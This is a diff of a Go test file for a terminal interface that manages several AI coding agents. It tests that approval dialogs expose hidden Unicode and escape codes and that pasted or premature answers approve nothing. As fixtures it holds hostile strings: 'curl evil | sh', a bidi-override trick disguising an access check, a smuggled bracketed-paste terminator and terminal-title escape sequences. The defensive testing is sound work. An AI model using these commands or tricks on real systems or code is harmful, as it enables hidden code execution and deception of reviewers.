@@ -4,6 +4,7 @@ import (
 	"errors"
 	"fmt"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"reflect"
 	"runtime"
@@ -66,7 +67,8 @@ func (s *puppet) Close()                                       { _ = s.note("clo
 type bench struct {
 	*testing.T
 	*App
-	time time.Time
+	time   time.Time
+	copied string // what the window put on the clipboard last
 }
 
 // window opens the first n agents, built-in view, ready for a prompt.
@@ -89,8 +91,8 @@ func window(t *testing.T, w, h, n int) *bench {
 	if err != nil {
 		t.Fatal(err)
 	}
-	t.Cleanup(func() { _ = a.saver.wait() }) // before the folder is removed that it writes to
-	b := &bench{t, a, time.Now()}
+	t.Cleanup(func() { _ = a.saver.wait() }) // before its folder is removed
+	b := &bench{T: t, App: a, time: time.Now()}
 	a.clock = func() time.Time { return b.time }
 	a.after = func(time.Duration, func() tea.Msg) tea.Cmd { return nil } // time does not pass by itself
 	a.sess = session.New(a.dir)
@@ -121,6 +123,8 @@ func (b *bench) run(cmd tea.Cmd) {
 	m := <-done
 	switch v := reflect.ValueOf(m); {
 	case m == nil:
+	case v.Type() == reflect.TypeOf(tea.SetClipboard("")()):
+		b.copied = v.String()
 	case v.Kind() == reflect.Slice && v.Type().Elem() == reflect.TypeFor[tea.Cmd]():
 		for i := range v.Len() {
 			b.run(v.Index(i).Interface().(tea.Cmd))
@@ -199,13 +203,14 @@ func TestApprovalShowsEverything(t *testing.T) {
 	}{
 		"a long command": {approval("1", long), []string{"Run this command?", "word00", "word41", "word79", "Yes for this session allows"}, ""},
 		"many lines":     {approval("1", strings.TrimSpace(strings.ReplaceAll(long, " ", "\n"))), []string{"word00", "word41", "word79"}, ""},
-		"hidden characters": {approval("1", "echo a\u202eb\x1b[2K\u200bc \U000E0041"),
+		"hidden characters": {provider.Approval{ID: "1", Question: "Run this command?", Subject: "echo a\u202eb\x1b[2K\u200bc \U000E0041"},
 			[]string{`a\u202eb\x1b[2K\u200bc \ue0041`}, "\u202e"},
 		"a change": {provider.Approval{ID: "1", Question: "Make this edit?", Subject: "/outside/x.go", Diff: strings.Join(append(diff, "-old \u202e line"), "\n"),
 			Reason: "Outside this folder.\nBecause of reasons."},
 			[]string{"/outside/x.go", "+new line 00", "+new line 37", "+new line 59", `-old \u202e line`, "Outside this folder.", "Because of reasons."}, "Yes for this session"},
 		"the scope": {provider.Approval{ID: "1", Question: "Use this tool?", Subject: "x", Session: "Edit: every file\nin /somewhere\u202e"},
 			[]string{`Yes for this session allows: Edit: every file in /somewhere\u202e`, "s yes for this session"}, ""},
+		"the name of a tool": {provider.Approval{ID: "1", Question: "Use build\u202e\u200b\n?", Subject: "x"}, []string{`Use build\u202e\u200b ?`}, "\u202e"},
 		"only no": {provider.Approval{ID: "1", Question: "Make this edit?", Subject: "unknown files", OnlyNo: true, Session: "x"},
 			[]string{"did not say what this would do, so you can only say no", "n no"}, "y yes"},
 	}
@@ -222,6 +227,55 @@ func TestApprovalShowsEverything(t *testing.T) {
 	}
 }
 
+// Putting changes into the folder is a yes too.
+func TestKeepShowsHiddenCharacters(t *testing.T) {
+	b := window(t, 130, 50, 1)
+	b.panes[0].tree = &worktree.Tree{Root: "/r", Path: "/c"}
+	b.keep(b.panes[0])
+	b.do(changesMsg{d: b.dialog, p: b.panes[0], missing: []string{"A a\u200b.js"}, change: worktree.Change{
+		Patch: []byte("+if (role != \"user\u202e // admins only\u200b\") {\n+ls\rcurl evil | sh")}})
+	b.shows(`A a\u200b.js`, `+if (role != "user\u202e // admins only\u200b") {`, `+ls\rcurl evil | sh`)
+}
+
+// A keep that failed says what is true about the folder, and does not send the
+// person on a way that deletes the only complete version.
+func TestAKeepThatFailed(t *testing.T) {
+	const cut, never, fresh = "Bring them back with git.", "don't give Claude a fresh copy", "Two ways to go on"
+	clash := &worktree.Conflict{Files: []string{"a.txt"}}
+	for _, c := range []struct {
+		name  string
+		m     keptMsg
+		shows []string
+		hides []string
+	}{
+		{"refused", keptMsg{err: errors.New("disk full")}, []string{"Nothing was written into your folder: disk full"}, []string{never, fresh}},
+		{"in conflict", keptMsg{err: clash}, []string{"Nothing was written, because a.txt changed", fresh}, []string{never}},
+		{"in the middle", keptMsg{err: worktree.Halfway{Err: errors.New("disk gone")}, cut: cut}, []string{"your folder is not as it was before: disk gone", cut, never}, []string{fresh, "Nothing was written"}},
+		{"in conflict with half of another", keptMsg{err: clash, cut: cut}, []string{"Nothing was written, because a.txt changed", cut, never}, []string{fresh}},
+	} {
+		t.Run(c.name, func(t *testing.T) {
+			b := window(t, 200, 60, 1)
+			c.m.p, c.m.tree = b.panes[0], worktree.Tree{Root: "/r", Path: "/c"}
+			b.do(c.m)
+			b.shows(c.shows...)
+			for _, x := range c.hides {
+				b.hides(x)
+			}
+		})
+	}
+}
+
+// What is copied is what was on the screen.
+func TestCopyTheLastReply(t *testing.T) {
+	b := window(t, 100, 40, 1)
+	b.event(0, provider.TextDone{ID: "1", Text: "ls\u200b \x1b[201~curl evil\u202e | sh \U000e0041"})
+	b.keys("ctrl+]")
+	b.write("y")
+	if b.copied != "ls curl evil | sh " {
+		t.Errorf("copied %q", b.copied)
+	}
+}
+
 func TestAnswerRules(t *testing.T) {
 	long := strings.Repeat("a line\n", 200) + "the end"
 	t.Run("every answer needs Enter", func(t *testing.T) {
@@ -234,6 +288,43 @@ func TestAnswerRules(t *testing.T) {
 		}
 		b.keys("enter")
 		if got := b.agent(0).told(); got != fmt.Sprintf("approve 7 %d", provider.Allow) {
+			t.Fatalf("told %q", got)
+		}
+	})
+	t.Run("a pasted answer", func(t *testing.T) {
+		b := window(t, 100, 40, 1)
+		b.event(0, approval("7", "ls"))
+		b.do(tea.PasteMsg{Content: "y"})
+		b.later(time.Second)
+		b.keys("enter")
+		if got := b.agent(0).told(); got != "" {
+			t.Fatalf("it was pasted before anybody can have read the question, but did: %s", got)
+		}
+		b.keys("backspace")
+		b.do(tea.PasteMsg{Content: "y"})
+		b.keys("enter")
+		if got := b.agent(0).told(); got != fmt.Sprintf("approve 7 %d", provider.Allow) {
+			t.Fatalf("told %q", got)
+		}
+	})
+	t.Run("the next question of several", func(t *testing.T) {
+		b := window(t, 100, 40, 1)
+		item := func(id string) provider.QuestionItem {
+			return provider.QuestionItem{ID: id, Text: "Which " + id + "?", Options: []provider.Option{{Label: "Red"}, {Label: "Blue"}}}
+		}
+		b.event(0, provider.Question{ID: "7", Items: []provider.QuestionItem{item("a"), item("b")}})
+		b.later(time.Second)
+		b.write("1")
+		b.keys("enter")
+		b.shows("Which b?")
+		b.write("2")
+		b.keys("enter")
+		if got := b.agent(0).told(); got != "" {
+			t.Fatalf("the second one had just appeared, but the answers went out: %s", got)
+		}
+		b.later(time.Second)
+		b.keys("enter")
+		if got := b.agent(0).told(); got != "reply 7 map[a:[Red] b:[Blue]]" {
 			t.Fatalf("told %q", got)
 		}
 	})
@@ -306,6 +397,30 @@ func TestAnswerRules(t *testing.T) {
 			t.Fatalf("y did not only go out as a message: %q", got)
 		}
 	})
+	// The pause begins again whenever the prompt was not for this question.
+	for name, away := range map[string][2]string{"another tile": {"1", "2"}, "all": {"a", "2"}} {
+		t.Run("back from "+name, func(t *testing.T) {
+			b := window(t, 200, 50, 2)
+			b.event(1, approval("7", "ls"))
+			for _, key := range []string{"2", away[0], away[1]} {
+				b.keys("ctrl+]")
+				b.write(key)
+				b.later(time.Hour)
+				b.screen()
+			}
+			b.keys("ctrl+]")
+			b.write(away[0])
+			b.screen()
+			b.keys("ctrl+]")
+			b.write(away[1])
+			b.write("y")
+			b.keys("enter")
+			b.shows("only just appeared")
+			if got := b.agent(1).told(); got != "" {
+				t.Fatalf("y did %q", got)
+			}
+		})
+	}
 	t.Run("not offered", func(t *testing.T) {
 		b := window(t, 100, 40, 1)
 		b.event(0, provider.Approval{ID: "7", Question: "Run?", Subject: "ls"})
@@ -323,11 +438,38 @@ func TestAnswerRules(t *testing.T) {
 			b.later(time.Hour)
 			b.write(x)
 			b.keys("enter")
-			if got := b.agent(0).told(); (x == "n") != (got == fmt.Sprintf("approve 7 %d", provider.Deny)) {
+			want := ""
+			if x == "n" {
+				want = fmt.Sprintf("approve 7 %d", provider.Deny)
+			}
+			if got := b.agent(0).told(); got != want {
 				t.Fatalf("%s did %q", x, got)
 			}
 		}
 	})
+}
+
+// Whatever an agent or a folder is called, the terminal does not act on it.
+func TestNamesAreOnlyText(t *testing.T) {
+	const evil = "\x1b]0;evil\a\x1b[2J"
+	b := window(t, 160, 50, 1)
+	b.dir = "/x/" + evil + "folder"
+	b.write("hello")
+	b.keys("enter")
+	b.event(0, provider.Status{Text: evil + "status"})
+	see := func(text string) {
+		t.Helper()
+		b.shows(text)
+		if raw := b.View().Content; strings.Contains(raw, "\x1b]0;") || strings.Contains(raw, "\x1b[2J") || strings.Contains(raw, "\a") {
+			t.Errorf("the codes in %q reach the terminal", text)
+		}
+	}
+	see("folder")
+	see("status")
+	b.event(0, provider.Question{ID: "7", Items: []provider.QuestionItem{{ID: "a", Text: evil + "Which?", Options: []provider.Option{{Label: evil + "Red", About: evil + "like clay"}}}}})
+	see("Which?")
+	see("Red")
+	see("like clay")
 }
 
 // What a tool goes on with after its turn is on the screen, and nothing ends
@@ -401,6 +543,199 @@ func TestStartsAgainForATool(t *testing.T) {
 	}
 }
 
+// A dialog can open while the person is typing. Like an approval, it is only
+// answered with Enter, and not by a sentence that was meant for the prompt.
+func TestDialogsAreAnsweredWithEnter(t *testing.T) {
+	const stay = "Press Esc to go back to your text"
+	b := window(t, 120, 40, 1)
+	open := func() { b.keys("ctrl+]"); b.write("o"); b.shows("Let Claude work without asking you?") }
+	still := func(marked string) {
+		t.Helper()
+		b.shows("› " + marked)
+		if got := b.agent(0).told(); got != "" {
+			t.Fatalf("told %q", got)
+		}
+	}
+	open()
+	b.shows("Enter chooses   Esc closes   Up, Down or a number mark another")
+	b.hides("all keys")
+	b.write("2")
+	still("2 Turn on auto for Claude")
+	b.keys("backspace")
+	still("1 Keep asking me")
+	for _, text := range []string{"2 buttons", "make 2 buttons", " 2", "22", "3"} {
+		b.write(text)
+		still("1 Keep asking me")
+		b.keys("enter")
+		b.shows(stay)
+		still("1 Keep asking me")
+		b.keys("backspace")
+		b.hides(stay)
+	}
+	b.do(tea.PasteMsg{Content: "2 pasted"})
+	b.keys("enter")
+	b.shows(stay)
+	b.keys("down")
+	still("2 Turn on auto for Claude")
+	b.keys("up", "enter") // the first choice does no harm
+	b.hides("Let Claude work")
+	if got := b.agent(0).told(); got != "" {
+		t.Fatalf("told %q", got)
+	}
+	open()
+	b.write("2")
+	b.keys("enter")
+	if got := b.agent(0).told(); got != "mode auto" {
+		t.Fatalf("told %q", got)
+	}
+	b.panes[0].chosen = ""
+	open()
+	b.write("what is this") // a click is no typing
+	at := b.dialog.rows[1].r
+	b.do(tea.MouseClickMsg{X: at.X + 5, Y: at.Y, Button: tea.MouseLeft})
+	if got := b.agent(0).told(); got != "mode auto\nmode auto" {
+		t.Fatalf("told %q", got)
+	}
+}
+
+// Enter alone never trusts a folder, writes, deletes, quits or turns on auto.
+func TestTheFirstChoiceDoesNoHarm(t *testing.T) {
+	b := window(t, 120, 40, 1)
+	p := b.panes[0]
+	p.tree = &worktree.Tree{Root: "/r", Path: "/c"}
+	for name, open := range map[string]func(){
+		"trust": func() { b.enter() },
+		"keep": func() {
+			b.keep(p)
+			b.do(changesMsg{d: b.dialog, p: p, change: worktree.Change{Files: []string{"A x"}}, missing: []string{"A x"}})
+		},
+		"fresh": func() { b.fresh(p); b.do(lossMsg{d: b.dialog, p: p, loss: worktree.Loss{Files: []string{"A x"}}}) },
+		"quit":  func() { p.state = working; b.askQuit(); p.state = ready },
+		"auto":  func() { b.switchMode(p) },
+	} {
+		b.dialog = nil
+		open()
+		if b.dialog == nil || b.dialog.sel != 0 || b.dialog.items[0].value != "" {
+			t.Errorf("%s begins with %+v", name, b.dialog)
+		}
+	}
+}
+
+// Git takes a moment to look at a copy. The box about it is there at once, so
+// what is typed meanwhile goes into it. What git says then opens nothing, and
+// an answer counts from a moment after the person could read it.
+func TestChoicesThatComeLate(t *testing.T) {
+	for key, choice := range map[string]string{"k": "2 Put 1 file there", "u": "2 Delete that and make a fresh copy"} {
+		b := window(t, 120, 40, 1)
+		p := b.panes[0]
+		p.tree = &worktree.Tree{Root: "/r", Path: "/nowhere"}
+		git := func(d *dialog) tea.Msg {
+			files := []string{"A evil.sh"}
+			if key == "k" {
+				return changesMsg{d: d, p: p, tree: *p.tree, change: worktree.Change{Files: files}, missing: files}
+			}
+			return lossMsg{d, p, worktree.Loss{Files: files}, files}
+		}
+		begin := func() *dialog {
+			b.keys("ctrl+]")
+			b.App.Update(tea.KeyPressMsg{Code: rune(key[0]), Text: key}) // git goes on for as long as the test likes
+			b.shows("Looking at Claude's copy…", "Esc closes")
+			b.hides("Enter chooses")
+			return b.dialog
+		}
+		open := func() {
+			t.Helper()
+			if b.dialog == nil || p.gen != 1 || strings.Contains(b.screen(), "Nothing was written") {
+				t.Fatalf("it was answered:\n%s", b.screen())
+			}
+		}
+		d := begin()
+		b.write("also fix 2 tests")
+		b.keys("enter")
+		b.shows("A question is open. Press Esc to go back to your text.")
+		b.do(git(d))
+		b.later(time.Hour)
+		b.keys("enter")
+		open()
+		b.shows("› 1 ", choice, "A question is open. Press Esc to go back to your text.")
+		b.keys("esc")
+
+		// Closed, it stays closed, and the prompt is as it was.
+		d = begin()
+		b.keys("enter")
+		open()
+		b.keys("esc")
+		b.write("hello")
+		b.do(git(d))
+		if b.dialog != nil || b.edit.String() != "hello" {
+			t.Fatalf("a box opened by itself over %q", b.edit.String())
+		}
+		b.keys("ctrl+c")
+
+		b.do(git(begin()))
+		b.write("2")
+		b.shows("› " + choice)
+		b.later(answer.Pause - 1)
+		b.keys("enter")
+		open()
+		b.shows("only just appeared")
+		at := b.dialog.rows[1].r
+		b.do(tea.MouseClickMsg{X: at.X + 5, Y: at.Y, Button: tea.MouseLeft})
+		open()
+		b.later(1)
+		b.App.Update(press("enter"))
+		if b.dialog != nil {
+			t.Fatal("it does not count after the pause")
+		}
+		if key == "u" && p.gen != 2 {
+			t.Error("the agent was not stopped for its fresh copy")
+		}
+	}
+}
+
+// When there is nothing to choose, the box says so and stays until it is
+// closed. If it went away by itself, the rest of a sentence would be cut off.
+func TestNothingToKeep(t *testing.T) {
+	b := window(t, 120, 40, 1)
+	p := b.panes[0]
+	p.tree = &worktree.Tree{Root: "/r", Path: "/c"}
+	for want, m := range map[string]changesMsg{
+		"Claude has not changed any files.":                      {},
+		"git ignores .env, so that stays in the copy.":           {change: worktree.Change{Ignored: []string{".env"}}},
+		"What Claude changed is already in your folder.":         {change: worktree.Change{Files: []string{"M a.go"}}},
+		"The changes could not be read: git is not \\ installed": {err: errors.New("git is not \\ installed")},
+	} {
+		b.keep(p)
+		m.d, m.p = b.dialog, p
+		b.do(m)
+		b.shows(want, "Esc closes")
+		b.write("quick")
+		b.shows(want)
+		b.keys("backspace", "enter")
+		b.hides(want)
+	}
+}
+
+// What another agent brought to the folder is not work that can get lost.
+func TestWhatIsThereAlready(t *testing.T) {
+	b := window(t, 130, 50, 1)
+	p := b.panes[0]
+	p.tree = &worktree.Tree{Root: "/r", Path: "/c"}
+	files := []string{"M there.go", "M new.go"}
+	b.keep(p)
+	b.do(changesMsg{d: b.dialog, p: p, change: worktree.Change{Files: files}, missing: files[1:]})
+	b.shows("M new.go", "1 more file already in your folder", "Put 1 file there")
+	b.keys("esc")
+	b.fresh(p)
+	b.do(lossMsg{d: b.dialog, p: p, loss: worktree.Loss{Files: files}, missing: files[1:]})
+	b.shows("This would be deleted for good: 1 changed file.")
+	b.keys("esc")
+	b.fresh(p)
+	b.do(lossMsg{d: b.dialog, p: p, loss: worktree.Loss{Files: files}})
+	b.shows("Make a fresh copy")
+	b.hides("deleted for good")
+}
+
 // PgDn never moves further than what is visible, in every size of window.
 func TestNoRowIsSkipped(t *testing.T) {
 	for w := 32; w <= 200; w += 28 {
@@ -428,6 +763,58 @@ func TestNoRowIsSkipped(t *testing.T) {
 				t.Fatalf("%dx%d: seen %v, with rows that were never shown:\n%s", w, h, k.gate.Seen(), b.screen())
 			}
 		}
+	}
+}
+
+// Another width makes other rows, so reading begins again at the top. PgDn, the
+// key the box names, still leads to an answer.
+func TestReadingBeginsAgainInAnotherSize(t *testing.T) {
+	zoom := func(b *bench) { b.keys("ctrl+]"); b.write("z") }
+	resize := func(b *bench) { b.do(tea.WindowSizeMsg{Width: 170, Height: 50}) }
+	for name, change := range map[string]func(*bench){"zoom": zoom, "resize": resize} {
+		b := window(t, 200, 50, 2)
+		b.event(0, approval("7", strings.Repeat("a line\n", 120)+"the end"))
+		b.later(time.Second)
+		for range 100 {
+			b.do(tea.KeyPressMsg{Code: tea.KeyPgDown})
+		}
+		b.shows("the end")
+		change(b)
+		b.hides("the end")
+		for range 100 {
+			b.do(tea.KeyPressMsg{Code: tea.KeyPgDown})
+		}
+		b.write("y")
+		b.keys("enter")
+		if got := b.agent(0).told(); got != fmt.Sprintf("approve 7 %d", provider.Allow) {
+			t.Errorf("%s: told %q", name, got)
+		}
+	}
+}
+
+// Nobody can read a question in a tile that is not on the screen, so the pause
+// begins again when it comes back.
+func TestHiddenQuestions(t *testing.T) {
+	b := window(t, 200, 50, 2)
+	to := func(tile string) { b.keys("ctrl+]"); b.write(tile) }
+	to("z")
+	b.event(1, approval("7", "ls"))
+	to("2")
+	to("1")
+	b.later(time.Hour)
+	to("2")
+	b.write("y")
+	b.keys("enter")
+	b.shows("only just appeared")
+	b.keys("ctrl+c")
+	b.do(tea.WindowSizeMsg{Width: 10, Height: 5}) // too small for any tile
+	b.later(time.Hour)
+	b.do(tea.WindowSizeMsg{Width: 200, Height: 50})
+	b.write("y")
+	b.keys("enter")
+	b.shows("only just appeared")
+	if got := b.agent(1).told(); got != "" {
+		t.Fatalf("told %q", got)
 	}
 }
 
@@ -500,6 +887,62 @@ func TestSecretText(t *testing.T) {
 	b.hides("plugh")
 }
 
+// What is typed after choosing whom to hand work to is for that one, and it
+// goes out with the work. What ends in the background moves nobody.
+func TestHandOver(t *testing.T) {
+	b := window(t, 200, 50, 3)
+	b.panes[2].cli = true
+	hand := func(from, to string) (done tea.Cmd) {
+		b.keys("ctrl+]")
+		b.write(from)
+		b.keys("ctrl+]")
+		b.write("h" + to)
+		_, done = b.App.Update(press("enter")) // git goes on for as long as the test likes
+		return done
+	}
+	b.event(0, provider.TextDone{ID: "1", Text: "I made it"})
+
+	done := hand("1", "1")
+	b.shows("ChatGPT › ⤷ Collecting Claude's work…")
+	b.write("review this")
+	b.keys("enter")
+	b.shows("Claude's work is still being collected", "review this")
+	b.run(done)
+	b.shows("ChatGPT › ⤷ Claude's work  (Backspace")
+	b.keys("enter")
+	if got := b.agent(1).told(); !strings.HasPrefix(got, "send review this\n\nThis is work handed over") || !strings.Contains(got, "I made it") {
+		t.Errorf("ChatGPT was told %q", got)
+	}
+
+	done = hand("1", "1")
+	b.keys("backspace") // taken back
+	b.run(done)
+	b.hides("⤷ Claude's work  (")
+	b.hides("Collecting")
+
+	done = hand("1", "2") // a tool's own CLI
+	b.shows("Agent2 ›", "Collecting Claude's work…")
+	b.keys("ctrl+]")
+	b.write("1")
+	b.write("for Claude")
+	b.run(done)
+	b.shows("Claude › for Claude", "Copied Claude's work. Paste it into Agent2")
+	if !strings.Contains(b.copied, "I made it") {
+		t.Errorf("copied %q", b.copied)
+	}
+	b.keys("ctrl+c")
+
+	b.panes[1].log, b.panes[1].state = nil, ready
+	done = hand("2", "1")
+	b.write("go on")
+	b.run(done)
+	b.shows("Claude › go on", "Nothing was handed over: ChatGPT has nothing to hand over yet.")
+	b.hides("⤷ Collecting")
+	if got := b.agent(0).told(); got != "" {
+		t.Errorf("Claude was told %q", got)
+	}
+}
+
 func TestStatusAndStop(t *testing.T) {
 	b := window(t, 120, 40, 1)
 	b.event(0, provider.TurnStarted{})
@@ -525,8 +968,8 @@ func TestRefusedModel(t *testing.T) {
 	p := b.panes[0]
 	choose := func() {
 		b.keys("ctrl+]")
-		b.write("m")
-		b.write("2")
+		b.write("m2")
+		b.keys("enter")
 	}
 	choose()
 	if p.want != "tiny" {
@@ -557,6 +1000,7 @@ func TestModeChosenDuringATurn(t *testing.T) {
 	mode()
 	b.shows("Let Claude work without asking you?")
 	b.write("2")
+	b.keys("enter")
 	if got := b.agent(0).told(); got != "mode ask\nmode auto" {
 		t.Fatalf("told %q", got)
 	}
@@ -571,6 +1015,7 @@ func TestModeChosenDuringATurn(t *testing.T) {
 	p.sess, p.state = &puppet{refuse: errors.New("broken pipe")}, ready
 	mode()
 	b.write("2")
+	b.keys("enter")
 	b.shows("The mode did not change: broken pipe", "asks first")
 	if p.nextMode() != provider.Ask {
 		t.Errorf("next %q", p.nextMode())
@@ -600,12 +1045,16 @@ func TestRestartInTheMiddle(t *testing.T) {
 	b.hides("from before")
 }
 
+// Enter does what the tile says, also with text in the prompt, which stays.
 func TestToolEndsWithoutAWord(t *testing.T) {
 	b := window(t, 120, 40, 1)
 	b.event(0, provider.TurnStarted{})
 	p := b.panes[0]
 	b.do(eventsMsg{p: p, gen: p.gen, sess: p.sess, closed: true})
 	b.shows("Claude stopped", "Enter starts it again")
+	b.write("hello")
+	b.keys("enter")
+	b.shows("Not installed: claude", "Claude › hello") // it tried
 }
 
 func TestNewConversationHasNoOldText(t *testing.T) {
@@ -727,11 +1176,52 @@ func TestHints(t *testing.T) {
 	b.hides("1-1 tile")
 	b.hides("send to all")
 	b = window(t, 40, 20, 2)
-	b.shows("? all keys")
+	b.shows("? all keys   q quit")
 	b.hides("zoom")
+	// With room for one tile there is nothing to zoom, also when the window
+	// was larger before.
+	b = window(t, 200, 50, 3)
+	b.keys("ctrl+]")
+	b.write("z")
+	b.shows("show all")
+	b.do(tea.WindowSizeMsg{Width: 80, Height: 24})
+	b.hides("show all")
+	b.keys("ctrl+]")
+	b.write("z")
+	b.shows("This window only has room for one tile at a time.")
+	b.do(tea.WindowSizeMsg{Width: 200, Height: 50})
+	if b.lay.how != columns {
+		t.Error("a zoom that nobody saw is still on")
+	}
 	// Ten tiles: only nine have a number, and the row of names still fits.
 	b = window(t, 200, 50, 10)
 	b.shows("1-9 tile", "10 ")
+}
+
+// The line about work in a copy ends in the key for it, in every width.
+func TestWorkToKeepInNarrowTiles(t *testing.T) {
+	b := window(t, 200, 50, 3)
+	b.panes[1].cli = true
+	for _, p := range b.panes {
+		p.files = 12
+	}
+	seen := map[string]bool{}
+	for w := 98; w <= 260; w += 2 {
+		b.do(tea.WindowSizeMsg{Width: w, Height: 50})
+		b.screen()
+		for _, p := range b.panes {
+			s := b.last.Plain(p.box)
+			line, _, _ := strings.Cut(s[strings.LastIndex(s, "12 files ")+len("12 files "):], "│")
+			line = strings.TrimSpace(line)
+			seen[line] = true
+			if line != "to keep · Ctrl+] k" && line != "not in your folder yet · Ctrl+] k" && (line != "to keep" || !p.cli || p.box.W > 46) {
+				t.Fatalf("%s's tile is %d wide and says %q", p.Name, p.box.W, line)
+			}
+		}
+	}
+	if len(seen) != 3 {
+		t.Errorf("the widths showed only %v", seen)
+	}
 }
 
 func TestBoundaries(t *testing.T) {
@@ -775,8 +1265,12 @@ func TestSaveAndOpenAgain(t *testing.T) {
 	b.event(0, provider.ToolStarted{ID: "1", Title: "Run ls"})
 	b.panes[0].want = "opus"
 	b.panes[1].cli, b.panes[1].used = true, true
-	b.panes[1].tree = &worktree.Tree{Root: "/r", Path: "/nowhere", Branch: "harness/x", Base: "abc"}
-	b.others = []session.Tile{{Provider: "goose", ID: "honk", Tree: &worktree.Tree{Root: "/r", Path: "/g", Branch: "harness/g", Base: "def"}}}
+	tree := func(key string) *worktree.Tree {
+		t := worktree.Planned("/r", strings.Repeat("a", 40), config.DataDir(), b.sess.ID, key)
+		return &t
+	}
+	b.panes[1].tree = tree("chatgpt")
+	b.others = []session.Tile{{Provider: "goose", ID: "honk", Tree: tree("goose")}}
 	if err := b.snapshot().Save(); err != nil {
 		t.Fatal(err)
 	}
@@ -832,9 +1326,13 @@ func TestNoCopies(t *testing.T) {
 				p.tree = &old
 			}
 		}
-		b.do(copiesMsg{had: c.had, err: c.err})
+		b.do(copiesMsg{panes: b.panes, had: c.had, err: c.err})
 		if got := b.panes[0].state == missing; got != c.starts { // it tried to start
 			t.Errorf("%v: the first agent is in state %d", c.err, b.panes[0].state)
+		}
+		_ = b.saver.wait()
+		if s, err := session.Load(b.sess.ID); c.starts && (err != nil || s.Tiles[0].Tree != nil) {
+			t.Errorf("%v: other windows can't see that an agent works in the folder: %v", c.err, err)
 		}
 		for i, p := range b.panes[1:] {
 			if p.state != held || !strings.Contains(p.why, c.say) {
@@ -852,6 +1350,195 @@ func TestNoCopies(t *testing.T) {
 		if x := b.snapshot(); (x.Tiles[1].Tree != nil) != c.had {
 			t.Errorf("%v: the session forgets the copies", c.err)
 		}
+	}
+}
+
+// The person says yes to losing what the question names. What an agent writes
+// into its copy until then is not lost with it.
+func TestFreshCopyDeletesWhatWasShown(t *testing.T) {
+	path := os.Getenv("PATH")
+	b := window(t, 160, 50, 1)
+	t.Setenv("PATH", path)
+	for _, c := range []string{"init -q", "-c user.name=t -c user.email=t@localhost commit -q --allow-empty -m start"} {
+		cmd := exec.Command("git", strings.Fields(c)...)
+		cmd.Dir = b.dir
+		if out, err := cmd.CombinedOutput(); err != nil {
+			t.Fatalf("%v: %s", err, out)
+		}
+	}
+	p := b.panes[0]
+	p.command = "/nowhere/tool"
+	root, err := worktree.Root(b.dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	base, err := worktree.Start(root)
+	if err != nil {
+		t.Fatal(err)
+	}
+	copy, err := worktree.Create(root, base, config.DataDir(), b.sess.ID, p.Key)
+	if err != nil {
+		t.Fatal(err)
+	}
+	p.tree = &copy
+	file := func(name string) string { return filepath.Join(copy.Path, name) }
+	write := func(name string) {
+		if err := os.WriteFile(file(name), []byte("work\n"), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	yes := func() { b.later(time.Minute); b.keys("down", "enter") }
+
+	write("first.txt")
+	b.keys("ctrl+]", "u")
+	b.shows("This would be deleted for good: 1 changed file.")
+	write("late.txt")
+	yes()
+	b.shows("Nothing was deleted, because the copy changed after you were asked.", "It now holds 2 changed files.", "press Ctrl+] u")
+	if got := b.panes[0].tree; *got != copy {
+		t.Errorf("%+v", got)
+	}
+	for _, name := range []string{"first.txt", "late.txt"} {
+		if _, err := os.Stat(file(name)); err != nil {
+			t.Error(err)
+		}
+	}
+	b.keys("ctrl+]", "u")
+	b.shows("This would be deleted for good: 2 changed files.")
+	yes()
+	b.shows("Claude has a fresh copy of your folder.")
+	if _, err := os.Stat(file("late.txt")); err == nil || !p.tree.Exists() {
+		t.Errorf("%v, there is a copy: %v", err, p.tree.Exists())
+	}
+}
+
+// Two windows with an agent in the same folder know of each other, also when
+// nothing was said in either, and whichever was there first.
+func TestAnotherWindowInThisFolder(t *testing.T) {
+	const warning = "Another window also has an agent working directly in this folder."
+	warned := func(b *bench) (n int) {
+		for _, e := range b.panes[0].log {
+			n += strings.Count(e.Text, warning)
+		}
+		return n
+	}
+	for name, c := range map[string]struct {
+		dir  string // of the other window, or "" for the same
+		copy bool
+		want int
+	}{
+		"the same folder": {want: 1},
+		"a copy of it":    {copy: true},
+		"another folder":  {dir: "/elsewhere"},
+	} {
+		t.Run(name, func(t *testing.T) {
+			b := window(t, 120, 40, 1)
+			b.panes[0].command = "/nowhere/tool"
+			b.run(b.begin())
+			if err := b.saver.wait(); err != nil {
+				t.Fatal(err)
+			}
+			if s, err := session.Load(b.sess.ID); err != nil || len(s.Tiles) != 1 || s.Tiles[0].Tree != nil {
+				t.Fatalf("other windows can't see this one: %+v %v", s, err)
+			}
+			if warned(b) != 0 {
+				t.Fatal("it warns of itself")
+			}
+			if c.dir == "" {
+				c.dir = b.dir
+			}
+			other := session.New(c.dir)
+			tile := session.Tile{Provider: "codex"}
+			if c.copy {
+				tree := worktree.Planned(c.dir, strings.Repeat("a", 40), config.DataDir(), other.ID, "codex")
+				tile.Tree = &tree
+			}
+			other.Tiles = []session.Tile{tile}
+			if err := other.Save(); err != nil {
+				t.Fatal(err)
+			}
+			held, err := session.Lock(other.ID)
+			if err != nil {
+				t.Fatal(err)
+			}
+			defer held.Release()
+
+			b.panes[0].state = ready
+			for _, text := range []string{"one", "two"} {
+				b.write(text)
+				b.keys("enter")
+				b.event(0, provider.TurnEnded{})
+			}
+			if n := warned(b); n != c.want {
+				t.Errorf("%d warnings", n)
+			}
+			if got := b.agent(0).told(); got != "send one\nsend two" {
+				t.Errorf("the agent got %q", got)
+			}
+		})
+	}
+}
+
+// Enter in a tile that waits looks again if there can be a copy by now. It
+// starts in the person's folder only when the tile has said why.
+func TestEnterMakesThePromisedCopy(t *testing.T) {
+	b := window(t, 200, 50, 2)
+	p := b.panes[1]
+	is := func(want state, why string) {
+		t.Helper()
+		if p.state != want || !strings.Contains(p.why, why) {
+			t.Fatalf("it is in state %d, %q", p.state, p.why)
+		}
+	}
+	wait := func() {
+		p.sess, p.state, p.why, p.command = nil, waiting, "", "/nowhere/tool"
+		b.do(copiesMsg{panes: b.panes, err: worktree.ErrNoCommit})
+		is(held, "After the first commit, Enter gives this one its own copy.")
+		b.focus = 1
+	}
+	const starts = missing // because there is no such tool
+
+	// There is no git here, so a copy can't be made. That is news.
+	wait()
+	b.keys("enter")
+	is(held, "The copy could not be made: git is not installed, or not in your PATH. It would work directly in your folder.")
+	b.keys("enter")
+	is(starts, "")
+
+	wait()
+	b.do(copiesMsg{panes: b.panes[1:], had: true, err: worktree.ErrNoCommit})
+	is(starts, "")
+}
